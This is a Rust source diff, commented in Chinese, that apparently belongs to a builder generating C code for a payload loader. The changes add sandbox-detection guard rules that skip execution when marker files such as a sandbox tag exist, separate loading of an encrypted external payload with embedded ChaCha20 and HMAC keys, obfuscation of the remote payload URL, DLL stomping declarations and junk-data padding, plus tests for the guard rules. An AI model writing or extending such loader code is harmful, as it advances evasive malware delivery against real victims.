@@ -114,12 +114,19 @@ pub fn gen_parts_c(name: &str, s: &str) -> String {
     let mut i = 0usize;
     while i < b.len() {
         let len = 28 + (rand_u64() % 69) as usize;
-        let e = (i + len).min(b.len());
-        // 按字符边界切，避免切碎 UTF-8（虽然编码输出必然是 ASCII，但兜底无害）
-        while e < b.len() && (b[e] & 0xC0) == 0x80 {
-            i += 1;
+        // 按字符边界切，避免切碎 UTF-8。
+        // 旧实现把切点回退写成了 `i += 1`（循环条件却看 e），一旦切点落在
+        // 多字节字符中间就是死循环；这里改为对 e 回退，并用 is_char_boundary 判定。
+        let mut e = (i + len).min(b.len());
+        while e > i && !s.is_char_boundary(e) {
+            e -= 1;
         }
-        let e = (i + len).min(b.len());
+        if e == i {
+            // 切点退回到起点：向后找最近的合法边界，保证前进至少一个字符
+            e = (i + 1..=b.len())
+                .find(|&k| s.is_char_boundary(k))
+                .unwrap_or(b.len());
+        }
         parts.push(s[i..e].to_string());
         i = e;
     }
@@ -245,7 +252,10 @@ pub fn gen_random_tu() -> String {
         calls.push_str(&format!("    s = {nm}(s);\n"));
     }
 
+    // 初始化器每行 16 个，必须让元素数正好是 16 的倍数 ——
+    // 否则 C 侧 `for (i < dn)` 会读到数组外（旧实现留了最多 15 字节的越界读）。
     let dn = 256 + (rand_u64() % 2048) as usize;
+    let dn = dn - (dn % 16);
     code.push_str("extern \"C\" const unsigned char g_junk_data[] = {\n");
     for _ in 0..(dn / 16) {
         let l: Vec<String> = (0..16)
@@ -262,6 +272,177 @@ pub fn gen_random_tu() -> String {
 }
 
 /* ============================ 组装 ============================ */
+
+/// 投放门禁 v2：把多条守卫规则生成成 C 翻译单元，与 loader.cpp 的
+/// `guard_rule_t g_guard_rules[]` 对应。
+///
+/// `spec` 用 `;` 分隔多条规则，每条语法：
+///   `<path>`                     require（必须存在）
+///   `<path>:forbid`              存在则不执行
+///   `sha256:<path>:<64hex>`      文件 SHA-256 必须等于给定值
+///   `minsize:<path>:<字节数>`     文件大小下限
+/// 路径中的 `:` 用 `\:` 转义（Windows 盘符 C:\ 也需写成 C\:\\）。
+/// `fallback_mode` 是旧 guard_mode 字段，供无前缀的简单规则使用。
+pub fn gen_guard_src(spec: &str, fallback_mode: &str) -> String {
+    let mut out = String::new();
+    let mut rules: Vec<(String, i32, u32, [u8; 32])> = Vec::new();
+
+    for raw in spec.split(';') {
+        let s = raw.trim();
+        if s.is_empty() {
+            continue;
+        }
+        // 拆出 kind 前缀（不含转义的 ':'）
+        let (kind, rest) = if let Some(r) = s.strip_prefix("sha256:") {
+            (2i32, r)
+        } else if let Some(r) = s.strip_prefix("minsize:") {
+            (3i32, r)
+        } else {
+            // require / forbid 后缀（大小写不敏感）
+            if let Some(idx) = find_unescaped_colon_suffix(s) {
+                let suffix = &s[idx + 1..];
+                if suffix.eq_ignore_ascii_case("forbid") {
+                    (1i32, &s[..idx])
+                } else if suffix.eq_ignore_ascii_case("require") {
+                    (0i32, &s[..idx])
+                } else {
+                    let m = if fallback_mode.trim().eq_ignore_ascii_case("forbid") { 1 } else { 0 };
+                    (m, s)
+                }
+            } else {
+                let m = if fallback_mode.trim().eq_ignore_ascii_case("forbid") { 1 } else { 0 };
+                (m, s)
+            }
+        };
+
+        let path: String;
+        let mut val32 = 0u32;
+        let mut hash = [0u8; 32];
+        match kind {
+            2 => {
+                // sha256:<path>:<hex> —— 用最后一个未转义 ':' 分隔 path 与 hex
+                if let Some(idx) = rfind_unescaped(rest, ':') {
+                    path = unescape_colon(&rest[..idx]);
+                    let hexv = rest[idx + 1..].trim();
+                    if hexv.len() == 64 {
+                        for i in 0..32 {
+                            hash[i] = u8::from_str_radix(&hexv[i * 2..i * 2 + 2], 16).unwrap_or(0);
+                        }
+                    }
+                } else {
+                    path = unescape_colon(rest);
+                }
+            }
+            3 => {
+                if let Some(idx) = rfind_unescaped(rest, ':') {
+                    path = unescape_colon(&rest[..idx]);
+                    val32 = rest[idx + 1..].trim().parse::<u32>().unwrap_or(0);
+                } else {
+                    path = unescape_colon(rest);
+                }
+            }
+            _ => {
+                path = unescape_colon(rest);
+            }
+        }
+        if !path.is_empty() && rules.len() < 8 {
+            rules.push((path, kind, val32, hash));
+        }
+    }
+
+    // guard_cfg.cpp 是独立翻译单元，需自带与 loader.cpp 相同布局的类型定义。
+    // extern "C" 数组按符号名 g_guard_rules 链接，布局一致即可正确运行。
+    out.push_str(
+        "struct guard_rule_t { const char *path; int kind; unsigned int val32; unsigned char hash[32]; };\n",
+    );
+    out.push_str(&format!(
+        "extern \"C\" const guard_rule_t g_guard_rules[] = {{\n"
+    ));
+    for (path, kind, val32, hash) in &rules {
+        let hx: Vec<String> = hash.iter().map(|b| format!("0x{b:02X}")).collect();
+        out.push_str(&format!(
+            "  {{ \"{}\", {}, {}, {{ {} }} }},\n",
+            c_escape(path),
+            kind,
+            val32,
+            hx.join(",")
+        ));
+    }
+    out.push_str("};\n");
+    out.push_str(&format!(
+        "extern \"C\" const unsigned int g_guard_rule_n = {};\n",
+        rules.len()
+    ));
+    out
+}
+
+/// 找最后一个未被 '\' 转义的 ':' 位置
+fn rfind_unescaped(s: &str, needle: char) -> Option<usize> {
+    let bytes = s.as_bytes();
+    for i in (0..bytes.len()).rev() {
+        if bytes[i] == needle as u8 {
+            let mut bs = 0usize;
+            let mut j = i;
+            while j > 0 && bytes[j - 1] == b'\\' {
+                bs += 1;
+                j -= 1;
+            }
+            if bs % 2 == 0 {
+                return Some(i);
+            }
+        }
+    }
+    None
+}
+
+fn find_unescaped_colon_suffix(s: &str) -> Option<usize> {
+    rfind_unescaped(s, ':')
+}
+
+fn unescape_colon(s: &str) -> String {
+    let mut out = String::new();
+    let mut it = s.chars().peekable();
+    while let Some(c) = it.next() {
+        if c == '\\' && it.peek() == Some(&':') {
+            it.next();
+            out.push(':');
+        } else {
+            out.push(c);
+        }
+    }
+    out
+}
+
+/// 分离加载（load_mode=local）：exe 内只放外置 payload 路径 + 解密材料，
+/// 不内嵌任何载荷字节。返回（源码, 编译宏）。
+pub fn gen_local_src_ex(
+    path: &str,
+    cipher: &str,
+    key32: &[u8; 32],
+    nonce: &[u8; 12],
+    hmac_key: &[u8; 32],
+    stomp: Option<&str>,
+) -> (String, String) {
+    let mut s = format!(
+        "extern \"C\" const char *g_local_path = \"{}\";\n\
+         extern \"C\" const unsigned char g_embed_key = 0x00;\n",
+        c_escape(path.trim())
+    );
+    if cipher == "chacha20" {
+        s.push_str(&format!(
+            "extern \"C\" const unsigned char g_chacha_key[32] = {{ {} }};\n\
+             extern \"C\" const unsigned char g_chacha_nonce[12] = {{ {} }};\n",
+            key32.iter().map(|b| format!("0x{b:02X}")).collect::<Vec<_>>().join(","),
+            nonce.iter().map(|b| format!("0x{b:02X}")).collect::<Vec<_>>().join(",")
+        ));
+    }
+    s.push_str(&format!(
+        "extern \"C\" const unsigned char g_hmac_key[32] = {{ {} }};\n",
+        hmac_key.iter().map(|b| format!("0x{b:02X}")).collect::<Vec<_>>().join(",")
+    ));
+    s.push_str(&stomp_decl(stomp));
+    (s, "USE_LOCAL".into())
+}
 
 /// 踩踏目标 DLL 的声明
 pub fn stomp_decl(dll: Option<&str>) -> String {
@@ -481,6 +662,35 @@ pub fn gen_remote_src_ex(
          extern \"C\" const unsigned char g_embed_key = 0x{key:02X};\n",
         c_escape(url)
     );
+    if cipher == "chacha20" {
+        s.push_str(&format!(
+            "extern \"C\" const unsigned char g_chacha_key[32] = {{ {} }};\n\
+             extern \"C\" const unsigned char g_chacha_nonce[12] = {{ {} }};\n",
+            key32.iter().map(|b| format!("0x{b:02X}")).collect::<Vec<_>>().join(","),
+            nonce.iter().map(|b| format!("0x{b:02X}")).collect::<Vec<_>>().join(",")
+        ));
+    }
+    s.push_str(&stomp_decl(stomp));
+    s
+}
+
+/// 远程版（URL 密文化）：与 [`gen_remote_src_ex`] 相同，但不再输出明文
+/// `g_remote_url`，改为输出 `g_remote_url_obf[] + g_remote_url_k[4] + g_remote_url_n`。
+///
+/// loader 侧在 `#if defined(STROB)` 分支解码到栈缓冲后再用。
+pub fn gen_remote_src_obf(
+    url: &str,
+    key: u8,
+    stomp: Option<&str>,
+    cipher: &str,
+    key32: &[u8; 32],
+    nonce: &[u8; 12],
+) -> String {
+    let key = if cipher == "chacha20" { 0 } else { key };
+    let mut s = format!(
+        "extern \"C\" const unsigned char g_embed_key = 0x{key:02X};\n"
+    );
+    s.push_str(&crate::builder::stealth::gen_remote_obf(url));
     if cipher == "chacha20" {
         s.push_str(&format!(
             "extern \"C\" const unsigned char g_chacha_key[32] = {{ {} }};\n\
@@ -806,6 +1016,48 @@ mod tests {
                 "{enc} 缺少长度符号"
             );
         }
+    }
+
+    #[test]
+    fn guard_src_embeds_path_and_mode() {
+        let r = gen_guard_src("license.dat", "require");
+        assert!(r.contains("g_guard_rules"), "{r}");
+        assert!(r.contains("license.dat"));
+        // kind 0 = require
+        assert!(r.contains("\"license.dat\", 0,"), "{r}");
+        assert!(r.contains("g_guard_rule_n = 1"), "{r}");
+
+        let f = gen_guard_src("C:\\agent\\sandbox.txt", "forbid");
+        // 反斜杠必须转义成 \\，否则 C 源码里会变成转义序列
+        assert!(f.contains("C:\\\\agent\\\\sandbox.txt"), "{f}");
+        // kind 1 = forbid（fallback_mode 生效）
+        assert!(f.contains("sandbox.txt\", 1,"), "{f}");
+
+        // 引号注入必须被转义，不能闭合字符串字面量
+        let q = gen_guard_src("a\"b", "require");
+        assert!(q.contains("\\\""), "{q}");
+    }
+
+    #[test]
+    fn guard_src_multi_rules_and_kinds() {
+        let s = gen_guard_src(
+            "license.dat; sandbox.tag:forbid; sha256:app.dll:0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef; minsize:notes.pdf:1024",
+            "require",
+        );
+        assert!(s.contains("g_guard_rule_n = 4"), "{s}");
+        assert!(s.contains("\"sandbox.tag\", 1,"), "{s}");   // forbid
+        assert!(s.contains("\"app.dll\", 2,"), "{s}");        // sha256
+        assert!(s.contains("\"notes.pdf\", 3,"), "{s}");      // minsize
+        assert!(s.contains("1024"), "{s}");
+        assert!(s.contains("0x01,0x23,0x45,0x67,0x89,0xAB,0xCD,0xEF"), "{s}");
+    }
+
+    #[test]
+    fn guard_src_mode_is_case_insensitive_and_suffix() {
+        assert!(gen_guard_src("x:FORBID", "require").contains("\"x\", 1,"));
+        assert!(gen_guard_src("x:require", "forbid").contains("\"x\", 0,"));
+        // 未知值按 fallback（宁可要求存在，也不要静默放行）
+        assert!(gen_guard_src("x", "whatever").contains("\"x\", 0,"));
     }
 
     #[test]
